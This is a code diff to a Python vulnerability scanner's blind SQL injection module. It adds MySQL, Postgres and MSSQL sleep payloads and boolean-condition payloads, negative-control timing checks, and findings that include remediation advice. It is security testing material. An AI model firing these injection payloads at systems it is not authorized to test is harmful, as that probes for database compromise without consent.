@@ -41,12 +41,20 @@ def _base(client: HttpClient) -> str:
 # firing MySQL `SLEEP()` at a SQLite backend is how the old detector produced
 # false positives.
 SLEEP_SECONDS = 3.0
-DELAY_THRESHOLD = 2.0  # response must be >= baseline + this to count as a hit
+# A hit needs a large, repeatable delta over BOTH the benign baseline and a
+# negative-control payload (same shape, sleep function neutralized). The
+# absolute floor is below SLEEP_SECONDS because proxies/statement timeouts
+# can truncate a 3s sleep; the sandwich (slow, fast-control, slow) is what
+# carries the proof, not the exact duration.
+DELAY_THRESHOLD = 1.4
+CONTROL_TOLERANCE = 0.75  # control must stay within baseline + this
 
 DB_PAYLOADS: dict[str, list[str]] = {
-    "mysql": ["' AND SLEEP(3)-- -", '" AND SLEEP(3)-- -', "1' AND SLEEP(3)#"],
-    "postgres": ["'; SELECT pg_sleep(3)--", "' AND 1=(SELECT 1 FROM pg_sleep(3))--"],
-    "mssql": ["'; WAITFOR DELAY '0:0:3'--"],
+    "mysql": ["' AND SLEEP(3)-- -", "1 AND SLEEP(3)", '" AND SLEEP(3)-- -',
+              "1' AND SLEEP(3)#"],
+    "postgres": ["'; SELECT pg_sleep(3)--", "' AND 1=(SELECT 1 FROM pg_sleep(3))--",
+                 "1 AND 1=(SELECT 1 FROM pg_sleep(3))"],
+    "mssql": ["'; WAITFOR DELAY '0:0:3'--", "1; WAITFOR DELAY '0:0:3'--"],
     # SQLite has no sleep function — time-based blind detection is not
     # applicable; error-based SQLi covers it (SQLite happily reveals errors).
 }
@@ -54,6 +62,7 @@ DB_PAYLOADS: dict[str, list[str]] = {
 # Error-string signatures used to fingerprint the backend DBMS.
 DB_ERROR_SIGNATURES = [
     ("sqlite", "SQLITE_ERROR"),
+    ("sqlite", "sqlite error"),
     ("sqlite", "sqlite3."),
     ("postgres", "PostgreSQL"),
     ("postgres", "syntax error at or near"),
@@ -96,9 +105,53 @@ def _fingerprint_db(client: HttpClient, base: str, surface: list[dict]) -> str |
                 if r is None:
                     continue
                 for db, sig in DB_ERROR_SIGNATURES:
-                    if sig in r.text:
+                    if sig.lower() in r.text.lower():
                         return db
     return None
+
+
+def _neutralize_sleep(payload: str) -> str:
+    """Negative-control twin of a sleep payload: identical shape/length class,
+    but the sleep primitive is renamed so no engine executes it. If the twin
+    is also slow, the delay is load/WAF, not SQL evaluation."""
+    out = payload
+    for a, b in (("pg_sleep", "pg_sleex"), ("SLEEP", "SLEEX"),
+                 ("WAITFOR", "WAITFOX")):
+        out = out.replace(a, b)
+    return out
+
+
+def _timing_proof(baseline: float, slow_samples: list[float],
+                  control_samples: list[float]) -> bool:
+    """Timing sandwich: every sleep sample slow, every control fast."""
+    if len(slow_samples) < 2 or not control_samples:
+        return False
+    return (min(slow_samples) - baseline >= DELAY_THRESHOLD
+            and max(control_samples) - baseline <= CONTROL_TOLERANCE
+            and min(slow_samples) - max(control_samples) >= DELAY_THRESHOLD)
+
+
+# Boolean-based blind pairs: two independently-shaped TRUE conditions and two
+# FALSE conditions. Proof = TRUE responses agree with each other, FALSE
+# responses agree with each other, and the two groups differ (after echo
+# normalization) — a single differing response is noise, not proof.
+BOOLEAN_PAIRS = [
+    ("' AND '1'='1", "' AND '1'='2"),
+    ("' AND 1=1-- -", "' AND 1=2-- -"),
+]
+
+
+def _norm_body(text: str, payload: str) -> str:
+    body = (text or "").replace(payload, "<P>")
+    # Volatile numbers (counts/timestamps) must not manufacture a difference.
+    return re.sub(r"\d+", "#", body)
+
+
+def _boolean_proof(true_bodies: list[str], false_bodies: list[str]) -> bool:
+    return (len(true_bodies) >= 2 and len(false_bodies) >= 2
+            and len(set(true_bodies)) == 1 and len(set(false_bodies)) == 1
+            and true_bodies[0] != false_bodies[0])
+
 
 
 @register
@@ -112,64 +165,99 @@ class BlindSQLi(AttackModule):
     def run(self, ctx: AttackContext) -> list[Finding]:
         findings: list[Finding] = []
         base = _base(ctx.client)
-        # Timing must not be polluted by the throttle: bypass it for this probe.
         saved_rate = ctx.client.rate_limit
         ctx.client.rate_limit = 0.0
         try:
             db = _fingerprint_db(ctx.client, base, ctx.surface)
-            if db == "sqlite":
-                return findings  # no sleep function; error-based module covers it
-            # Only test sleep canaries matching the detected engine (or all, if
-            # the DBMS could not be fingerprinted).
-            engines = [db] if db in DB_PAYLOADS else list(DB_PAYLOADS)
-
-            for sink in ctx.surface:
-                params = list(sink.get("params") or []) or ["q", "id", "search", "query", "name"]
+            # A fingerprint from one endpoint does not prove every sink shares
+            # that engine, and SQLite sinks still answer boolean-blind probes,
+            # so never bail out on "sqlite": test the matched engine first,
+            # then the rest, under the timing sandwich (a wrong-engine sleep
+            # simply errors fast and cannot confirm).
+            engines = ([db] if db in DB_PAYLOADS else []) + \
+                [e for e in DB_PAYLOADS if e != db]
+            # DB-shaped sinks first so a request budget cannot starve the
+            # lookup/search endpoints blind SQLi actually lives on.
+            sinks = sorted(
+                (s for s in ctx.surface if s.get("path")),
+                key=lambda s: 0 if SQL_PATH_HINTS.search(s["path"]) else 1)[:24]
+            seen: set[tuple[str, str]] = set()
+            for sink in sinks:
+                params = list(dict.fromkeys(
+                    sink.get("params") or ["q", "id", "search"]))[:3]
                 for param in params:
-                    benign = f"{base}{sink['path']}?{urlencode({param: 'pgblbase'})}"
-                    # Baseline = fastest of two benign timings (rules out a slow
-                    # first-hit / cold start).
-                    baseline = min(_timed_get(ctx.client, benign),
-                                   _timed_get(ctx.client, benign))
-                    for engine in engines:
-                        for payload in DB_PAYLOADS[engine]:
-                            url = f"{base}{sink['path']}?{urlencode({param: payload})}"
-                            # Two consecutive slow responses: a single latency
-                            # spike must not become a finding. `slow` = the
-                            # faster of the two (worst case for the attacker).
-                            e1 = _timed_get(ctx.client, url)
-                            e2 = _timed_get(ctx.client, url)
-                            slow = min(e1, e2)
-                            if slow >= SLEEP_SECONDS and (slow - baseline) >= DELAY_THRESHOLD:
-                                findings.append(Finding(confidence="confirmed", 
-                                    title="Blind SQL injection (time-based, confirmed)",
-                                    severity="critical",
-                                    category="sql-injection",
-                                    endpoint=url,
-                                    description=(
-                                        f"Parameter `{param}` consistently delayed the response "
-                                        f"({slow:.2f}s vs {baseline:.2f}s baseline) for a "
-                                        f"{engine} sleep canary — the value reaches a SQL query "
-                                        "and is evaluated as code."
-                                    ),
-                                    remediation="Use parameterized queries / prepared statements; never concatenate input into SQL.",
-                                    evidence=Evidence(
-                                        method="GET", url=url, status=200,
-                                        response_body=(
-                                            f"baseline={baseline:.2f}s payload_min={slow:.2f}s "
-                                            f"delta={slow - baseline:.2f}s (threshold {DELAY_THRESHOLD}s, "
-                                            f"engine={engine})"
-                                        ),
-                                    ),
-                                    tags=["sqli", "blind", "time-based"],
-                                ))
-                                break  # one confirmed hit per parameter is enough
-                        else:
-                            continue
-                        break
+                    if (sink["path"], param) in seen:
+                        continue
+                    seen.add((sink["path"], param))
+                    hit = self._timing_hit(ctx, base, sink["path"], param, engines)
+                    if hit is None and SQL_PATH_HINTS.search(sink["path"]):
+                        hit = self._boolean_hit(ctx, base, sink["path"], param)
+                    if hit is not None:
+                        findings.append(hit)
         finally:
             ctx.client.rate_limit = saved_rate
         return findings
+
+    def _timing_hit(self, ctx, base, path, param, engines):
+        benign = f"{base}{path}?{urlencode({param: 'pgblbase'})}"
+        baseline = min(_timed_get(ctx.client, benign),
+                       _timed_get(ctx.client, benign))
+        if baseline > 2.0:
+            return None  # endpoint already slow; timing cannot prove anything
+        for engine in engines:
+            for payload in DB_PAYLOADS[engine]:
+                url = f"{base}{path}?{urlencode({param: payload})}"
+                first = _timed_get(ctx.client, url)
+                if first - baseline < DELAY_THRESHOLD:
+                    continue
+                # Sandwich: control twin must be fast, sleep must repeat.
+                control_url = f"{base}{path}?{urlencode({param: _neutralize_sleep(payload)})}"
+                control = _timed_get(ctx.client, control_url)
+                second = _timed_get(ctx.client, url)
+                if not _timing_proof(baseline, [first, second], [control]):
+                    continue
+                return Finding(confidence="confirmed",
+                    title="Blind SQL injection (time-based, confirmed)",
+                    severity="critical", category="sql-injection", endpoint=url,
+                    description=(
+                        f"Parameter `{param}` delayed the response twice "
+                        f"({first:.2f}s, {second:.2f}s vs {baseline:.2f}s baseline) "
+                        f"for a {engine} sleep canary, while the neutralized "
+                        f"control twin answered in {control:.2f}s — the value "
+                        "reaches a SQL query and is evaluated as code."),
+                    remediation="Use parameterized queries / prepared statements; never concatenate input into SQL.",
+                    evidence=Evidence(method="GET", url=url, status=200,
+                        response_body=(
+                            f"baseline={baseline:.2f}s sleep=[{first:.2f}s,{second:.2f}s] "
+                            f"control={control:.2f}s engine={engine}")),
+                    tags=["sqli", "blind", "time-based"])
+        return None
+
+    def _boolean_hit(self, ctx, base, path, param):
+        true_bodies, false_bodies, last_url = [], [], ""
+        for true_p, false_p in BOOLEAN_PAIRS:
+            for payload, bucket in ((true_p, true_bodies), (false_p, false_bodies)):
+                url = f"{base}{path}?{urlencode({param: payload})}"
+                r = ctx.client.get(url)
+                if r is None or r.status_code != 200:
+                    return None
+                bucket.append(_norm_body(r.text, payload))
+                last_url = url
+        if not _boolean_proof(true_bodies, false_bodies):
+            return None
+        return Finding(confidence="confirmed",
+            title="Blind SQL injection (boolean-based, confirmed)",
+            severity="critical", category="sql-injection", endpoint=last_url,
+            description=(
+                f"Parameter `{param}` answers TRUE SQL conditions one way and "
+                "FALSE conditions another, consistently across two "
+                "independently-shaped condition pairs (echo-normalized) — "
+                "the value is evaluated inside a SQL query."),
+            remediation="Use parameterized queries / prepared statements; never concatenate input into SQL.",
+            evidence=Evidence(method="GET", url=last_url, status=200,
+                response_body=(f"true_len={len(true_bodies[0])} "
+                               f"false_len={len(false_bodies[0])} pairs=2")),
+            tags=["sqli", "blind", "boolean-based"])
 
 
 # ---------------------------------------------------------------------------
